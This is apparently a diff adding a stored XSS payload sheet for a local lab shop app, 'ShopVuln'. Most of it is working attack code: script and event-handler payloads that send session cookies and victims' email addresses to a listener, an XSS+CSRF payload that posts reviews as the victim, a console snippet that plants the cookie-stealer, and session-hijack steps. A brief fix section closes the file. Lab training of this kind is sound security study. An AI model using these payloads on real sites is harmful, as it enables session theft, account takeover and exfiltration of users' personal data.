@@ -1,0 +1,76 @@
+==============================================================
+                    STORED XSS - PAYLOADS
+==============================================================
+Target      : ShopVuln (local lab) - http://127.0.0.1:8787/
+Vulnerable  : includes/shop.php:74-75 (review body rendered without h())
+Injection   : Product page -> "Your review" -> Review textarea -> Save review
+Triggers    : Every user who opens that product page
+Listener    : python3 -m http.server 9000 --bind 127.0.0.1
+
+
+--------------------------------------------------------------
+1. Proof of concept (alert)
+--------------------------------------------------------------
+<script>alert('Stored XSS')</script>
+
+<img src=x onerror=alert(document.domain)>
+
+<svg onload=alert(1)>
+
+
+--------------------------------------------------------------
+2. Steal session cookie  (requires HttpOnly disabled - app.php:9)
+--------------------------------------------------------------
+<img src=x onerror="location='http://127.0.0.1:9000/?c='+encodeURIComponent(document.cookie)">
+
+<script>location='http://127.0.0.1:9000/?c='+encodeURIComponent(document.cookie)</script>
+
+<svg onload="location='http://127.0.0.1:9000/?c='+encodeURIComponent(document.cookie)">
+
+Listener result : GET /?c=shopvuln_session%3D<session-id>
+Decode          : %3D = "="  ->  shopvuln_session=<session-id>
+
+
+--------------------------------------------------------------
+3. Steal victim's email (works even with HttpOnly enabled)
+--------------------------------------------------------------
+<img src=x onerror="fetch('?page=profile').then(r=>r.text()).then(t=>location='http://127.0.0.1:9000/?d='+encodeURIComponent(t.match(/[\w.+-]+@[\w.-]+/)))">
+
+Listener result : GET /?d=<victim-email>
+?d=null         : victim was not signed in
+
+
+--------------------------------------------------------------
+4. XSS + CSRF - victim posts a review without knowing
+--------------------------------------------------------------
+<script>fetch('?page=product&id=2',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'rating=1&body=hacked'})</script>
+
+
+--------------------------------------------------------------
+5. Replace an existing review from the browser console
+   (use when the old payload redirects before you can edit)
+   Run on the home page, change id=1 to the product id
+--------------------------------------------------------------
+fetch('?page=product&id=1', {
+  method: 'POST',
+  headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+  body: 'rating=5&body=' + encodeURIComponent(
+    `<img src=x onerror="location='http://127.0.0.1:9000/?c='+encodeURIComponent(document.cookie)">`)
+}).then(r => console.log('saved', r.status));
+
+
+--------------------------------------------------------------
+Session hijack with stolen cookie
+--------------------------------------------------------------
+1. Open incognito -> http://127.0.0.1:8787/
+2. F12 -> Application -> Cookies -> http://127.0.0.1:8787
+3. Set  shopvuln_session = <stolen session-id>   (Path: /)
+4. F5 -> Account  -> signed in as the victim
+
+
+--------------------------------------------------------------
+Fix
+--------------------------------------------------------------
+shop.php:75 -> '<p class="review">' . h($review['body']) . '</p>'
+app.php:15  -> remove 'unsafe-inline' from script-src
+app.php:9   -> 'httponly' => true
